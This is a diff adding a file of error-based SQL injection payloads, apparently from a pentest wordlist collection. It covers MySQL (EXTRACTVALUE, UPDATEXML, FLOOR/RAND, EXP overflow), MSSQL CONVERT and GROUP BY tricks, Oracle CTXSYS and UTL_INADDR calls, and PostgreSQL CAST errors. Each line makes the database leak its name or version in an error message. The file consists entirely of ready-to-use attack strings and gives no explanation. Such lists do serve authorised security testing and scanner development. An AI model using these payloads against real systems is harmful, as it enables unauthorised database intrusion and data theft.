@@ -1,0 +1,44 @@
+# SQL Injection - Error-Based Payloads
+# MySQL - ExtractValue
+' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))--
+' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT @@version),0x7e))--
+" AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))--
+1 AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))--
+1' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))--
+') AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))--
+')) AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()),0x7e))--
+
+# MySQL - UpdateXML
+' AND UPDATEXML(1,CONCAT(0x7e,(SELECT database()),0x7e),1)--
+' AND UPDATEXML(1,CONCAT(0x7e,(SELECT @@version),0x7e),1)--
+1 AND UPDATEXML(1,CONCAT(0x7e,(SELECT database()),0x7e),1)--
+1' AND UPDATEXML(1,CONCAT(0x7e,(SELECT database()),0x7e),1)--
+
+# MySQL - FLOOR (count/group-by rand)
+' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT database()),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT @@version),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+
+# MySQL - Double Query
+' UNION SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x--
+
+# MySQL - EXP overflow
+' AND EXP(~(SELECT * FROM (SELECT database())a))--
+
+# MSSQL
+' AND 1=CONVERT(INT,(SELECT @@version))--
+' AND 1=CONVERT(INT,(SELECT DB_NAME()))--
+'; SELECT CONVERT(INT,@@version)--
+1' AND 1=CONVERT(INT,(SELECT @@version))--
+
+# MSSQL - GROUP BY
+' AND 1=2 UNION SELECT 1,2,3,@@version,5 HAVING 1=1--
+' GROUP BY column HAVING 1=1--
+
+# Oracle
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version))--
+' AND 1=UTL_INADDR.GET_HOST_NAME((SELECT banner FROM v$version))--
+' OR 1=UTL_INADDR.GET_HOST_ADDRESS((SELECT banner FROM v$version))--
+
+# PostgreSQL
+' AND 1=CAST((SELECT version()) AS INT)--
+' AND 1=CAST((SELECT current_database()) AS INT)--
